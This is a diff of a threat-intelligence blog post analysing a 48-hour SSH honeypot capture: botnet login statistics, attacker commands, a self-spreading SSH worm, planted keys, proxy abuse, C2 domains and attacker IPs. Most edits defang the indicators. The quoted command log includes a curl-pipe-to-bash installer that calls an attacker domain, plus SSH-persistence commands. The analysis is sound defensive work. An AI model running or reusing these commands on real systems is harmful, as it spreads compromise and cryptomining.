@@ -29,7 +29,7 @@ There's a particular kind of joy in watching somebody check how much RAM your im
 
 ## The bait
 
-If you're going to lie to botnets, lie big. I configured Cowrie to impersonate a 32-core Intel Xeon production server with 64GB of RAM, because nothing attracts cryptominers like the promise of free compute they didn't pay for.
+If you're going to lie to botnets, lie big. I configured Cowrie to impersonate a production server with a 16-core, 32-thread Intel Xeon and 64GB of RAM, because nothing attracts cryptominers like the promise of free compute they didn't pay for.
 
 The honeypot presented itself as:
 
@@ -90,7 +90,7 @@ That works out to a new source IP every 7.7 minutes on average. I didn't have to
 | Total SSH sessions | 6,501 |
 | Successful logins | 4,004 |
 | Failed logins | 2,529 |
-| Commands executed | 1,916 |
+| Commands recorded | 1,916 |
 | Failed commands | 353 |
 | File downloads | 225 |
 | File uploads | 45 |
@@ -99,7 +99,9 @@ That works out to a new source IP every 7.7 minutes on average. I didn't have to
 | Unique malware samples | 12 |
 | Unique HASSH fingerprints | 37 |
 
-The login success rate was 61.3%. I had Cowrie configured to accept common credentials, so most bots got in on their first or second try. The 38.7% that failed were using credentials so obscure that even a honeypot configured to be maximally welcoming couldn't justify letting them in. These are bots trying passwords like `smo@@kkklss` and `3245gs5662d34` -- which, as we'll see shortly, are not random at all.
+I configured Cowrie to accept common credentials. Of the 6,533 login outcomes it logged, 4,004 were successes (61.3%) and 2,529 were failures. That's a percentage of login attempts, not SSH sessions. A single session can include several attempts, and these totals don't tell me how many bots got in on their first or second try.
+
+Some of the passwords looked like somebody had fallen asleep on the keyboard: `smo@@kkklss` and `3245gs5662d34`, for instance. As we'll see shortly, they're not random at all.
 
 The busiest hour was 2026-04-28 between 7-8 PM UTC, with 3,036 events -- roughly 50 per minute. Something was clearly running a campaign.
 
@@ -202,7 +204,7 @@ After logging in, every bot follows roughly the same script: fingerprint the box
      43  netstat -tulpn | head -10
      33  rm /tmp/bendi.py
      33  python3 /tmp/bendi.py
-     31  bash <(curl -sL https://raw.githubusercontent.com/.../install.sh) -e https://sexy.pp.ua ...
+     31  bash <(curl -sL hxxps://raw[.]githubusercontent[.]com/.../install.sh) -e hxxps://sexy[.]pp[.]ua ...
      10  cat /proc/cpuinfo | grep name | wc -l
 ```
 
@@ -210,7 +212,7 @@ That first command -- `chattr -ia .ssh; lockr -ia .ssh` -- strips the immutable 
 
 Then comes the SSH key injection. 214 sessions planted the same RSA public key, commenting it as `mdrfckr`. I'll get to that key and its friends shortly.
 
-The `cat /proc/cpuinfo | grep name | wc -l` is particularly interesting. That's a bot checking how many CPU cores the machine has *before* deciding whether to deploy a miner. My fake 32-core Xeon was answering "32", which presumably made several cryptominers very excited before they ran into the fact that nothing on this machine actually executes.
+The `cat /proc/cpuinfo | grep name | wc -l` is particularly interesting. That's a bot counting logical CPUs, presumably *before* deciding whether to deploy a miner. My fake Xeon had 16 cores and 32 threads, so the answer was "32". I imagine several cryptominers got very excited before they discovered the shell was imaginary too.
 
 * * *
 
@@ -267,14 +269,14 @@ All three variants share the same architecture:
 
 1. **Scanner service** (`scan-runner.service`): Uses `masscan` for high-speed port scanning, then multithreaded `paramiko` for SSH credential brute-forcing with passwords including `LeitboGi0ro` and `123@@@`
 2. **Provisioner service** (`file-monitor.service`): Watches scan results, auto-deploys the worm to newly compromised hosts
-3. **Komari monitoring agent**: Phones home to `sexy.pp.ua` with system stats so the operator can admire their fleet
-4. **Telegram C2**: Sends notifications to a Telegram bot (token: `7431501378:AAH...`) every time a new host is compromised
+3. **Komari monitoring agent**: Phones home to `sexy[.]pp[.]ua` with system stats so the operator can admire their fleet
+4. **Telegram C2**: Sends notifications to a Telegram bot every time a new host is compromised
 
 The worm's lifecycle: scan random IP ranges for SSH → brute-force with known botnet passwords → upload itself → install as systemd services → start scanning from the new host → repeat. It's an MLM scheme, but for servers.
 
-The operator runs a deduplication API at `sou.pp.ua` to avoid re-compromising the same box twice, and maintains an exclusion list at `del.sou.pp.ua/del.txt` -- a file listing 77 hosts that should be left alone (presumably the operator's own infrastructure, or hosts belonging to people angry enough to cause problems).
+The operator runs a deduplication API at `sou[.]pp[.]ua` to avoid re-compromising the same box twice, and maintains an exclusion list at `del[.]sou[.]pp[.]ua/del.txt` -- a file listing 77 hosts that should be left alone (presumably the operator's own infrastructure, or hosts belonging to people angry enough to cause problems).
 
-They also maintain a target list at `del.sou.pp.ua/ip_ranges.txt` containing massive Oracle Cloud CIDR ranges. So if you're running an Oracle Cloud VM with SSH exposed: congratulations, you are specifically on someone's menu.
+They also maintain a target list at `del[.]sou[.]pp[.]ua/ip_ranges.txt` containing massive Oracle Cloud CIDR ranges. So if you're running an Oracle Cloud VM with SSH exposed: congratulations, you are specifically on someone's menu.
 
 ### Campaign 2: RedTail -- the multi-architecture cryptominer
 
@@ -333,20 +335,20 @@ Both keys serve the same purpose: even if the password gets changed, even if the
 72 sessions attempted to use the honeypot as an SSH tunnel -- a SOCKS proxy through my server to the wider internet. Here's where they tried to go:
 
 ```
-   54  ip-who.com:80
-   10  141.101.90.1:3478
-    5  ipv4.icanhazip.com:443
-    2  google.com:443
-    1  81.19.77.166:587
+   54  ip-who[.]com:80
+   10  141[.]101[.]90[.]1:3478
+    5  ipv4[.]icanhazip[.]com:443
+    2  google[.]com:443
+    1  81[.]19[.]77[.]166:587
 ```
 
-`ip-who.com` and `icanhazip.com` are IP-checking services. The bots are verifying that the tunnel works by checking "what's my IP through this proxy?" If it returns the honeypot's IP instead of their own, the tunnel is live. 54 sessions did this, which means 54 bots were testing whether they could use my server as a laundromat for their traffic.
+`ip-who[.]com` and `icanhazip[.]com` are IP-checking services. The bots are verifying that the tunnel works by checking "what's my IP through this proxy?" If it returns the honeypot's IP instead of their own, the tunnel is live. 54 sessions did this, which means 54 bots were testing whether they could use my server as a laundromat for their traffic.
 
-`141.101.90.1:3478` is a Cloudflare STUN server -- used for WebRTC NAT traversal. Someone was trying to set up voice/video relay through my server. Creative.
+`141[.]101[.]90[.]1:3478` is a Cloudflare STUN server -- used for WebRTC NAT traversal. Someone was trying to set up voice/video relay through my server. Creative.
 
-And `81.19.77.166:587` is SMTP submission port. Someone was trying to relay spam through my honeypot. Port 587 is authenticated email submission. This is how your Gmail spam folder gets its content -- compromised servers acting as unwitting mail relays.
+And `81[.]19[.]77[.]166:587` is SMTP submission port. Someone was trying to relay spam through my honeypot. Port 587 is authenticated email submission. This is how your Gmail spam folder gets its content -- compromised servers acting as unwitting mail relays.
 
-`google.com:443` is just a connectivity check. Even botnets need to know if the internet works.
+`google[.]com:443` is just a connectivity check. Even botnets need to know if the internet works.
 
 * * *
 
@@ -382,7 +384,7 @@ Most sessions were brutally short:
 | 30 seconds - 2 minutes | 226 (3.5%) |
 | Over 2 minutes | 35 (0.5%) |
 
-Average session: 6.3 seconds. The median was 1.5 seconds. Nearly half of all sessions connected, logged in, planted an SSH key or ran `uname`, and disconnected in under two seconds. These are not humans. These are assembly lines.
+Average session: 6.3 seconds. The median was 1.5 seconds. Nearly half of all sessions were over in under two seconds. These are not humans. These are assembly lines.
 
 ![i am speed](https://media.giphy.com/media/nqYXNf3aK6EvK/giphy.gif)
 
@@ -398,18 +400,18 @@ The bendi.py worm was kind enough to hardcode all its C2 infrastructure in plain
 
 | Domain | Purpose |
 |---|---|
-| `sou.pp.ua` | Central API -- deduplication, coordination |
-| `del.sou.pp.ua` | Exclusion list, target IP ranges, install scripts |
-| `sexy.pp.ua` | Komari monitoring dashboard |
-| Telegram bot `7431501378:AAH...` | Real-time compromise notifications |
+| `sou[.]pp[.]ua` | Central API -- deduplication, coordination |
+| `del[.]sou[.]pp[.]ua` | Exclusion list, target IP ranges, install scripts |
+| `sexy[.]pp[.]ua` | Komari monitoring dashboard |
+| Telegram bot | Real-time compromise notifications |
 
-The `.pp.ua` TLD is a free Ukrainian subdomain service, popular with malware operators because registration requires approximately zero identity verification. The operator registered three subdomains on it and built an entire C2 platform.
+The `pp[.]ua` domain offers free Ukrainian subdomains, popular with malware operators because registration requires approximately zero identity verification. The operator used three subdomains and built an entire C2 platform.
 
-The exclusion list at `del.sou.pp.ua/del.txt` contained 77 IP addresses that the worm was instructed to skip. These are presumably the operator's own machines, or infrastructure belonging to people who complained loudly enough. In the malware economy, an exclusion list is a customer service department.
+The exclusion list at `del[.]sou[.]pp[.]ua/del.txt` contained 77 IP addresses that the worm was instructed to skip. These are presumably the operator's own machines, or infrastructure belonging to people who complained loudly enough. In the malware economy, an exclusion list is a customer service department.
 
-The target scan list at `del.sou.pp.ua/ip_ranges.txt` was specifically loaded with Oracle Cloud CIDR ranges. Not AWS. Not GCP. Not Azure. Oracle Cloud. Whoever runs this worm has figured out that Oracle's free-tier VMs -- with their generous ARM compute and permissive security lists -- are an all-you-can-eat buffet. As someone running an Oracle Cloud free-tier VM, I feel personally targeted, because I literally am.
+The target scan list at `del[.]sou[.]pp[.]ua/ip_ranges.txt` was specifically loaded with Oracle Cloud CIDR ranges. Not AWS. Not GCP. Not Azure. Oracle Cloud. Whoever runs this worm has figured out that Oracle's free-tier VMs -- with their generous ARM compute and permissive security lists -- are an all-you-can-eat buffet. As someone running an Oracle Cloud free-tier VM, I feel personally targeted, because I literally am.
 
-The Komari monitoring agent (installed from GitHub, no less -- `github.com/komari-monitor/komari-agent`) phones home to `sexy.pp.ua` with system metrics. The operator can see CPU usage, memory, uptime, and network stats for every compromised host in a clean web dashboard. It's a botnet fleet management tool, and it looks nicer than most startups' internal dashboards. I've seen Series A companies with worse observability.
+The Komari monitoring agent (installed from GitHub, no less -- `github.com/komari-monitor/komari-agent`) phones home to `sexy[.]pp[.]ua` with system metrics. The operator can see CPU usage, memory, uptime, and network stats for every compromised host in a clean web dashboard. It's a botnet fleet management tool, and it looks nicer than most startups' internal dashboards. I've seen Series A companies with worse observability.
 
 * * *
 
@@ -437,26 +439,26 @@ Two Go fingerprints account for 57% of all traffic. These are mass-scanning tool
 The top 15 IPs by session count:
 
 ```
-  1,441  103.61.122.229     (IN)
-    686  176.65.132.129     (RU)
-    531  103.192.199.168    (IN)
-    271  172.83.83.85       (US)
-    184  139.59.74.51       (IN)
-    184  103.150.30.30      (IN)
-    164  139.59.11.181      (IN)
-    108  193.32.162.151     (NL)
-     77  192.109.200.238    (NL)
-     72  157.151.175.225    (US)
-     72  138.2.232.2        (US - Oracle Cloud)
-     70  102.210.148.92     (ZA)
-     59  80.94.92.182       (NL)
-     59  129.213.137.74     (US - Oracle Cloud)
-     58  54.38.52.18        (FR - OVH)
+  1,441  103[.]61[.]122[.]229     (IN)
+    686  176[.]65[.]132[.]129     (RU)
+    531  103[.]192[.]199[.]168    (IN)
+    271  172[.]83[.]83[.]85       (US)
+    184  139[.]59[.]74[.]51       (IN)
+    184  103[.]150[.]30[.]30      (IN)
+    164  139[.]59[.]11[.]181      (IN)
+    108  193[.]32[.]162[.]151     (NL)
+     77  192[.]109[.]200[.]238    (NL)
+     72  157[.]151[.]175[.]225    (US)
+     72  138[.]2[.]232[.]2        (US - Oracle Cloud)
+     70  102[.]210[.]148[.]92     (ZA)
+     59  80[.]94[.]92[.]182       (NL)
+     59  129[.]213[.]137[.]74     (US - Oracle Cloud)
+     58  54[.]38[.]52[.]18        (FR - OVH)
 ```
 
 One IP in India generated 1,441 sessions -- 22% of all traffic, from a single host. That's roughly one session every two minutes for the entire 48-hour period. The bot never stopped, never slowed down, never took a break. I respect the stamina. I do not respect anything else about this.
 
-Multiple Oracle Cloud IPs appear in the attacker list (`138.2.232.2`, `129.213.137.74`, `129.153.121.56`, etc.) -- compromised Oracle VMs being used to scan for more Oracle VMs. The worm has already turned Oracle's free tier into a self-sustaining ecosystem. It's less of a botnet and more of a homeowners' association where everybody breaks into each other's houses.
+Multiple Oracle Cloud IPs appear in the attacker list (`138[.]2[.]232[.]2`, `129[.]213[.]137[.]74`, `129[.]153[.]121[.]56`, etc.) -- compromised Oracle VMs being used to scan for more Oracle VMs. The worm has already turned Oracle's free tier into a self-sustaining ecosystem. It's less of a botnet and more of a homeowners' association where everybody breaks into each other's houses.
 
 * * *
 
@@ -494,6 +496,6 @@ If you want to run your own honeypot, [Cowrie](https://github.com/cowrie/cowrie)
 
 The 48-hour dataset is interesting, but the diminishing returns set in fast. After the first 12 hours, the attack patterns stabilized and the same campaigns kept cycling. The novelty is in the first wave; after that, it's the same bots, same payloads, same SSH keys, on repeat. The internet's offense is automated, relentless, and deeply unoriginal.
 
-But every so often, someone types `curl2` into the fake shell to test if it's real, and you remember: somewhere behind all the automation, a human wrote this code. A human registered `sexy.pp.ua`. A human chose `mdrfckr` as their SSH key comment. A human decorated their worm identifier with radioactive emoji.
+But every so often, someone types `curl2` into the fake shell to test if it's real, and you remember: somewhere behind all the automation, a human wrote this code. A human registered `sexy[.]pp[.]ua`. A human chose `mdrfckr` as their SSH key comment. A human decorated their worm identifier with radioactive emoji.
 
 The internet is full of people. Some of them are just having a worse day than you.
